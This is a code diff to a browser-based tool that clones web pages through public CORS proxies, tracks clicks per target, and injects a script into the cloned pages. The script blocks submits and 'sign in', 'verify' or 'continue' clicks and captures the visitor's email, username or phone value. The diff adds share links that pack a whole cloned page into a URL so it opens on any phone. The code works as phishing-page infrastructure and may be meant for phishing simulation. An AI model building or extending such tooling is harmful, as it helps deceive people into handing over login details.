@@ -25,6 +25,30 @@ function save(){try{localStorage.setItem(K,JSON.stringify(DB))}catch(e){toast('S
 function toast(m){var d=document.createElement('div');d.className='toast';d.textContent=m;document.body.appendChild(d);setTimeout(function(){d.remove()},2800)}
 function baseUrl(){return location.origin+location.pathname.replace(/index\.html$/,'')}
 function pageLink(slug){return baseUrl()+'#/p/'+slug}
+
+function b64u(bytes){var s='';for(var i=0;i<bytes.length;i++)s+=String.fromCharCode(bytes[i]);return btoa(s).replace(/\+/g,'-').replace(/\//g,'_').replace(/=+$/,'')}
+function unb64u(str){var s=String(str).replace(/-/g,'+').replace(/_/g,'/');var pad=s.length%4?4-s.length%4:0;while(pad--)s+='=';var bin=atob(s);var out=new Uint8Array(bin.length);for(var i=0;i<bin.length;i++)out[i]=bin.charCodeAt(i);return out}
+async function packPage(p){
+  var json=JSON.stringify({n:p.name,t:p.title,h:p.html,m:p.mode});
+  var bytes=new TextEncoder().encode(json);
+  if(window.CompressionStream){
+    try{
+      var st=new Blob([bytes]).stream().pipeThrough(new CompressionStream('deflate-raw'));
+      return 'z'+b64u(new Uint8Array(await new Response(st).arrayBuffer()));
+    }catch(e){}
+  }
+  return 'r'+b64u(bytes);
+}
+async function unpackPage(d){
+  var kind=String(d).charAt(0),bytes=unb64u(String(d).slice(1));
+  if(kind==='z'){
+    var st=new Blob([bytes]).stream().pipeThrough(new DecompressionStream('deflate-raw'));
+    bytes=new Uint8Array(await new Response(st).arrayBuffer());
+  }
+  var o=JSON.parse(new TextDecoder().decode(bytes));
+  return {id:'shared',name:o.n||'Shared page',title:o.t||o.n||'Shared page',slug:'shared',html:o.h||'',source:'share',sourceUrl:'',mode:o.m||'live',onSubmit:'success',nextPageId:'',successVariant:'thanks',layout:null,image:'',created:nowIso()};
+}
+async function shareLink(p){return pageLink(p.slug)+'?d='+(await packPage(p))}
 function targetLink(t){return baseUrl()+'#/t/'+t.token}
 
 function sha(s){
@@ -74,7 +98,11 @@ function cleanHtml(raw,sourceUrl){
     doc.querySelectorAll('[src]').forEach(function(el){try{el.setAttribute('src',new URL(el.getAttribute('src'),base).href)}catch(e){}});
     doc.querySelectorAll('a[href]').forEach(function(el){var h=el.getAttribute('href');if(h&&h.indexOf('#')!==0){try{el.setAttribute('href',new URL(h,base).href)}catch(e){}}});
   }
-  return {html:doc.body?doc.body.innerHTML:'',title:((doc.querySelector('title')||{}).textContent||'').trim()};
+  doc.querySelectorAll('link[href]').forEach(function(lk){try{lk.setAttribute('href',new URL(lk.getAttribute('href'),base||location.href).href)}catch(e){}});
+  var headCss='';
+  doc.querySelectorAll('style').forEach(function(st){headCss+=st.outerHTML});
+  doc.querySelectorAll('link[rel~="stylesheet"][href]').forEach(function(lk){headCss+='<link rel="stylesheet" href="'+lk.getAttribute('href')+'">'});
+  return {html:headCss+(doc.body?doc.body.innerHTML:''),title:((doc.querySelector('title')||{}).textContent||'').trim()};
 }
 
 var INJECT='<scr'+'ipt>(function(){function grab(){var i=document.querySelector("input[type=email],input[name*=mail i],input[type=text],input[name*=user i],input[name*=phone i]");return i?i.value:""}function send(){try{parent.postMessage({wm:1,email:grab()},"*")}catch(e){}}document.addEventListener("submit",function(e){e.preventDefault();send()},true);document.addEventListener("click",function(e){var b=e.target.closest("button,[role=button],input[type=submit],a");if(!b)return;var t=(b.innerText||b.value||b.getAttribute("aria-label")||"").toLowerCase();if(/sign in|log ?in|verify|continue|next|submit|unlock|claim|proceed|confirm|send/.test(t)){e.preventDefault();send()}},true)})();</scr'+'ipt>';
@@ -89,7 +117,7 @@ function go(p){location.hash='#'+p}
 
 function render(){
   var r=route();
-  if(r.indexOf('/p/')===0)return renderPublicPage(r.slice(3),null);
+  if(r.indexOf('/p/')===0){var rest=r.slice(3),qi=rest.indexOf('?');return renderPublicPage(qi<0?rest:rest.slice(0,qi),null,qi<0?'':rest.slice(qi+1))}
   if(r.indexOf('/t/')===0)return renderTrackedClick(r.slice(3));
   if(r.indexOf('/s/')===0)return renderSubmitLanding(r.slice(3));
   if(r==='/'||r==='')return renderLanding();
@@ -314,33 +342,23 @@ function buildFromFiles(files){
   });
 }
 async function fetchThroughProxy(u){
-  var proxies=['/api/fetch?url='+encodeURIComponent(u),'https://api.allorigins.win/raw?url='+encodeURIComponent(u),'https://corsproxy.io/?'+encodeURIComponent(u),'https://api.codetabs.com/v1/proxy?quest='+encodeURIComponent(u)];
-  for(var i=0;i<proxies.length;i++){
-    try{var r=await fetch(proxies[i]);if(r.ok){var t=await r.text();if(t&&t.length>300)return t}}catch(e){}
+  var list=['/api/fetch?url='+encodeURIComponent(u),
+            'https://api.allorigins.win/raw?url='+encodeURIComponent(u),
+            'https://corsproxy.io/?'+encodeURIComponent(u),
+            'https://api.codetabs.com/v1/proxy?quest='+encodeURIComponent(u)];
+  var best=null;
+  for(var i=0;i<list.length;i++){
+    try{
+      var r=await fetch(list[i]);
+      if(!r.ok)continue;
+      var t=await r.text();
+      if(!t||t.length<200)continue;
+      if(!/<html|<body|<div|<form|<style/i.test(t))continue;
+      if(t.length>600)return t;
+      if(!best)best=t;
+    }catch(e){}
   }
-  return null;
-}
-function absUrl(u,base){try{return new URL(u,base).href}catch(e){return u}}
-async function inlineCss(html,base){
-  try{
-    var doc=new DOMParser().parseFromString(html,'text/html');
-    var fix=function(css,ref){return css.replace(/url\((['"]?)([^)'"]+)\1\)/g,function(m,q,u){if(/^data:|^#/.test(u))return m;return 'url('+q+absUrl(u,ref)+q+')'})};
-    var links=Array.prototype.slice.call(doc.querySelectorAll('link[rel~="stylesheet"][href]')).slice(0,10);
-    for(var i=0;i<links.length;i++){
-      var href=absUrl(links[i].getAttribute('href'),base);
-      var css=await fetchThroughProxy(href);
-      if(css&&css.length>20&&!/^\s*</.test(css)){
-        var st=doc.createElement('style');st.textContent=fix(css,href);
-        links[i].parentNode.replaceChild(st,links[i]);
-      }
-    }
-    Array.prototype.slice.call(doc.querySelectorAll('style')).forEach(function(st){st.textContent=fix(st.textContent,base)});
-    Array.prototype.slice.call(doc.querySelectorAll('img[src],source[src]')).forEach(function(el){el.setAttribute('src',absUrl(el.getAttribute('src'),base))});
-    Array.prototype.slice.call(doc.querySelectorAll('a[href]')).forEach(function(el){var h=el.getAttribute('href');if(h&&h.charAt(0)!=='#'&&h.indexOf('javascript:')!==0)el.setAttribute('href',absUrl(h,base))});
-    Array.prototype.slice.call(doc.querySelectorAll('script,iframe,noscript')).forEach(function(el){el.remove()});
-    Array.prototype.slice.call(doc.querySelectorAll('[integrity]')).forEach(function(el){el.removeAttribute('integrity')});
-    return '<!doctype html>'+doc.documentElement.outerHTML;
-  }catch(e){return html}
+  return best;
 }
 function addPage(name,title,html,source,sourceUrl,layout){
   var slug=slugify(name)+'-'+Math.random().toString(36).slice(2,6);
@@ -358,8 +376,8 @@ function renderPages(){
     return '<div class="pcard"><div class="thumb">'+(live?'':'<span class="ribbon">Test</span>')+'<iframe srcdoc="'+esc(pageDoc(p))+'"></iframe></div>'+
     '<div class="body"><div class="row" style="justify-content:space-between"><h3 class="nm">'+esc(p.name)+'</h3><span class="pill '+(live?'live':'test')+'">'+(live?'live':'test')+'</span></div>'+
     '<div class="mono" style="margin:4px 0 12px">'+esc(pageLink(p.slug))+'</div>'+
-    '<div class="row"><button class="btn sm" data-copy="'+esc(pageLink(p.slug))+'">Copy link</button>'+
-    '<a class="btn sm" href="'+pageLink(p.slug)+'" target="_blank" rel="noopener">Open</a>'+
+    '<div class="row"><button class="btn sm" data-copyid="'+p.id+'">Copy link</button>'+
+    '<button class="btn sm" data-open="'+p.id+'">Open</button>'+
     '<button class="btn sm" data-edit="'+p.id+'">Editor</button>'+
     '<button class="btn sm '+(live?'':'pri')+'" data-mode="'+p.id+'">'+(live?'Set test':'Set live')+'</button>'+
     '<button class="btn sm danger" data-del="'+p.id+'">Delete</button></div></div></div>';
@@ -376,11 +394,18 @@ function renderPages(){
   }});
 }
 function bindCommon(){
-  $$('[data-copy]').forEach(function(b){b.onclick=function(){
-    var v=b.dataset.copy;
-    if(navigator.clipboard&&navigator.clipboard.writeText)navigator.clipboard.writeText(v).then(function(){toast('Link copied')}).catch(function(){prompt('Copy this link',v)});
-    else prompt('Copy this link',v);
+  function copyText(v){if(navigator.clipboard&&navigator.clipboard.writeText)return navigator.clipboard.writeText(v).then(function(){toast('Link copied. It opens on any phone.')}).catch(function(){prompt('Copy this link',v)});prompt('Copy this link',v)}
+  $$('[data-copyid]').forEach(function(b){b.onclick=function(){
+    var p=getPage(b.dataset.copyid);if(!p)return;
+    b.textContent='Building...';
+    shareLink(p).then(function(v){b.textContent='Copy link';copyText(v)}).catch(function(){b.textContent='Copy link';copyText(pageLink(p.slug))});
   }});
+  $$('[data-open]').forEach(function(b){b.onclick=function(){
+    var p=getPage(b.dataset.open);if(!p)return;
+    b.textContent='Opening...';
+    shareLink(p).then(function(v){b.textContent='Open';window.open(v,'_blank')}).catch(function(){b.textContent='Open';window.open(pageLink(p.slug),'_blank')});
+  }});
+  $$('[data-copy]').forEach(function(b){b.onclick=function(){copyText(b.dataset.copy)}});
   $$('[data-edit]').forEach(function(b){b.onclick=function(){go('/edit/'+b.dataset.edit)}});
 }
 
@@ -695,9 +720,17 @@ function renderSettings(){
 function publicShell(inner,ribbon){
   app.innerHTML=(ribbon?'<div style="background:#B4740A;color:#fff;font:600 11px Inter,system-ui;letter-spacing:.14em;text-transform:uppercase;padding:8px;text-align:center">Test mode · not counted as live</div>':'')+inner;
 }
-function renderPublicPage(slug,token){
+function qsParam(qs,k){var m=new RegExp('[?&]'+k+'=([^&]*)').exec('?'+(qs||''));return m?decodeURIComponent(m[1]):''}
+function notFoundShell(){publicShell('<div class="center" style="text-align:center"><h2 class="serif" style="font-size:28px">Page not found</h2><p class="muted">This link is incomplete. Copy the whole link, including everything after the question mark.</p><a class="btn" href="'+baseUrl()+'">Home</a></div>')}
+function renderPublicPage(slug,token,qs){
   var p=pageBySlug(slug);
-  if(!p){publicShell('<div class="center" style="text-align:center"><h2 class="serif" style="font-size:28px">Page not found</h2><p class="muted">This link does not match a page.</p><a class="btn" href="'+baseUrl()+'">Home</a></div>');return}
+  if(p)return drawPublic(p,token);
+  var d=qsParam(qs,'d');
+  if(d){unpackPage(d).then(function(sp){drawPublic(sp,token)}).catch(function(){notFoundShell()});return}
+  notFoundShell();
+}
+function drawPublic(p,token){
+  if(!p){notFoundShell();return}
   publicShell('<div id="pw" style="min-height:calc(100vh - '+(p.mode==='live'?'0px':'35px')+')"></div>',p.mode!=='live');
   var pw=$('#pw');
   pw.innerHTML=p.html||'<div style="font:15px system-ui;padding:60px;text-align:center;color:#999">This page has no content yet.</div>';
